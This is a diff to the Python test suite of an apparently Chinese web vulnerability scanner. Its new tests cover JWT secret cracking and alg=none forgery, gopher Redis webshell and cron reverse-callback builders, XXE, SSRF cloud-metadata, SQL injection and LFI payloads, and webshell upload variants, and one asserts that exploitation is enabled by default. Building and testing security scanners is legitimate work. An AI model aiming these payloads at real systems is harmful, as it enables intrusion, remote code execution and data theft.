@@ -88,11 +88,15 @@ def test_risk_score_and_grade():
     assert r.risk_score() == 0 and r.risk_grade() == "良好"
     r.add("SQL 注入", "CRITICAL", "x")
     r.add("XSS", "HIGH", "y")
-    assert r.risk_score() == 60
+    assert r.risk_score() == 25 + 12 == 37
     assert r.risk_grade() == "高危"
-    # 评分封顶 100
-    for i in range(5):
-        r.add("SQL 注入", "CRITICAL", f"c{i}")
+    # 同一类别重复叠加被 PER_CATEGORY_CAP 限制，避免单个模块刷爆总分
+    for i in range(20):
+        r.add("SQL 注入", "CRITICAL", f"重复{i}")
+    assert r.risk_score() == 30 + 12
+    # 总分封顶 100
+    for i in range(10):
+        r.add(f"虚构类别{i}", "CRITICAL", f"c{i}")
     assert r.risk_score() == 100
     assert r.risk_grade() == "严重"
 
@@ -108,10 +112,10 @@ def test_summary_counts():
 def test_in_scope_locks_host():
     cfg = ScanConfig(target="http://example.com")
     assert cfg.in_scope("http://example.com/a") is True
-    # 默认锁定目标主机（含其子域），但不允许其它主机
+    # 默认锁定目标主机本身（不含其子域），但不允许其它主机
     assert cfg.in_scope("http://evil.com") is False
     assert cfg.in_scope("http://example.com.evil.com") is False
-    assert cfg.in_scope("http://sub.example.com") is True
+    assert cfg.in_scope("http://sub.example.com") is False
 
 
 def test_in_scope_suffix():
@@ -496,6 +500,149 @@ def test_total_checks_v12():
     from core.engine import total_checks, PLAN
     assert total_checks() > 9000          # v12: PoC 库 8600+ 使总量破万
     assert len(PLAN) >= 62
+
+
+# ---------------- v12.1: 版本 / canary / 模板支持 / 去重 ----------------
+def test_version_source_of_truth():
+    import os
+    import re
+    from core.version import __version__, __tool_version__
+    assert __version__.startswith("12.")
+    assert __tool_version__ == f"WebVulnScanner v{__version__}"
+    path = os.path.join(os.path.dirname(__file__), "..", "pyproject.toml")
+    with open(path, encoding="utf-8") as f:
+        text = f.read()
+    assert re.search(r'^version\s*=\s*"%s"' % re.escape(__version__), text, re.M)
+
+
+def test_canary_usable():
+    from core.version import canary_usable, DEFAULT_CANARY
+    assert canary_usable("abc.oast.me") is True
+    assert canary_usable(DEFAULT_CANARY) is False      # 默认占位符
+    assert canary_usable("") is False
+    assert canary_usable("x.example.com") is False     # RFC 2606 保留域
+
+
+def test_template_supported():
+    from core.poc_engine import template_supported
+    assert template_supported({"requests": [{"method": "GET", "path": ["/"]}]}) is True
+    assert template_supported({"requests": [{"raw": ["GET / HTTP/1.1"]}]}) is True
+    assert template_supported({"requests": [{"method": "GET", "race": True}]}) is False
+    assert template_supported({"requests": [{"method": "TRACE"}]}) is False
+    assert template_supported({"code": [{"engine": ["python"]}]}) is False
+
+
+def test_tag_dedup_keeps_higher_severity():
+    r = ScanResult("t")
+    assert r.add("安全头缺失", "LOW", "缺 X", tag="hdr:x-frame-options") is True
+    assert r.add("安全头缺失", "MEDIUM", "缺 X（更准）", tag="hdr:x-frame-options") is True
+    assert r.add("安全头缺失", "LOW", "缺 X（噪音）", tag="hdr:x-frame-options") is False
+    assert len(r.findings) == 2
+
+
+def test_info_category_discount():
+    r = ScanResult("t")
+    for i in range(50):
+        r.add("安全头缺失", "LOW", f"h{i}")
+    assert r.risk_score() < 50          # 配置类打折，不会把目标抬成高危
+
+
+def test_set_cookie_list_parse():
+    from utils.http import parse_set_cookie
+    name, value, attrs = parse_set_cookie(
+        "sid=abc123; Path=/; Expires=Wed, 21 Oct 2026 07:28:00 GMT; HttpOnly")
+    assert name == "sid" and value == "abc123"
+    assert attrs["path"] == "/" and "httponly" in attrs
+    assert "secure" not in attrs
+
+
+# ---------------- v12.2 利用级能力 ----------------
+
+def test_jwt_sign_verify_and_crack():
+    from modules.jwt_check import sign_hs, verify_hs, forge_none, crack_hs
+    header = {"alg": "HS256", "typ": "JWT"}
+    payload = {"sub": "1", "role": "user"}
+    tok = sign_hs(header, payload, "secret")
+    assert tok.count(".") == 2
+    assert verify_hs(tok, "secret") is True
+    assert verify_hs(tok, "wrong") is False
+    # 内置字典里就有 "secret"，应能爆破出来
+    secret, alg = crack_hs(tok)
+    assert secret == "secret" and alg == "HS256"
+    # alg=none 伪造：签名段为空
+    forged = forge_none(header, payload)
+    import base64, json
+    head = json.loads(base64.urlsafe_b64decode(forged.split(".")[0] + "=="))
+    assert head["alg"] == "none" and forged.endswith(".")
+
+
+def test_payload_generators():
+    from modules.payloads import (generate, gopher_redis_webshell,
+                                  gopher_redis_cron, java_cmd, php_cmd)
+    assert "ysoserial.jar" in java_cmd("id", "CommonsCollections5")
+    assert "phpggc" in php_cmd("id")
+    g = gopher_redis_webshell("10.0.0.5", 6379, "/var/www/html/s.php")
+    assert g.startswith("gopher://10.0.0.5:6379/_") and "%0d%0a" in g
+    assert "CONFIG" in g and "dbfilename" in g
+    cron = gopher_redis_cron("127.0.0.1", 6379, "1.2.3.4", 9001)
+    assert "/var/spool/cron/" in cron and "1.2.3.4" in cron
+    assert generate("python", "id")                 # base64 pickle
+    try:
+        generate("nope", "id")
+        raise AssertionError("未知类型应抛 ValueError")
+    except ValueError:
+        pass
+
+
+def test_xxe_payload_builders():
+    from modules.xxe import build_file_payload, build_oob_payload, build_error_payload
+    p = build_file_payload("file:///etc/passwd")
+    assert "<!ENTITY xxe SYSTEM" in p and "file:///etc/passwd" in p
+    oob = build_oob_payload("abc.example")
+    assert "% remote SYSTEM" in oob and "http://abc.example" in oob
+    assert "%file;" in build_error_payload("file:///etc/passwd")
+
+
+def test_ssrf_metadata_table():
+    from modules.ssrf import METADATA_TARGETS, REDIS_GOPHER
+    urls = " ".join(t[1] for t in METADATA_TARGETS)
+    assert "169.254.169.254" in urls
+    assert "metadata.google.internal" in urls
+    assert "100.100.100.200" in urls          # 阿里云
+    assert "metadata.tencentyun.com" in urls  # 腾讯云
+    assert "file:///etc/passwd" in urls
+    assert REDIS_GOPHER.startswith("gopher://")
+
+
+def test_sqli_union_payload_and_lfi_cmd():
+    from modules.sqli import SQLiScanner
+    p = SQLiScanner._union_payload("1", ["NULL", "concat(0x7c,version())"])
+    assert p == "1' UNION SELECT NULL,concat(0x7c,version())-- -"
+    from modules.lfi import build_cmd_payloads, build_marked_command
+    assert any("id" in x for x in build_cmd_payloads("id"))
+    marked = build_marked_command("id")
+    payload, start, end = marked[0]
+    assert start in payload and end in payload and "id" in payload
+
+
+def test_upload_form_and_candidates():
+    from modules.upload import UploadScanner
+    html = ('<form action="/api/up" method="post">'
+            '<input type="text" name="title">'
+            '<input type="file" name="avatar"></form>')
+    field, extra = UploadScanner._file_field(html)
+    assert field == "avatar" and extra == {"title": "wvs"}
+    names = [v[0] for v in
+             __import__("modules.upload", fromlist=["VARIANTS"]).VARIANTS]
+    assert "wvs.php" in names and ".htaccess" in names
+
+
+def test_exploit_config_defaults():
+    cfg = ScanConfig("http://x")
+    assert cfg.exploit is True                  # v12.2 默认开启利用级
+    assert cfg.exploit_cmd == "id"
+    assert cfg.upload_probe_only is False
+    assert cfg.dump_limit == 20
 
 
 if __name__ == "__main__":
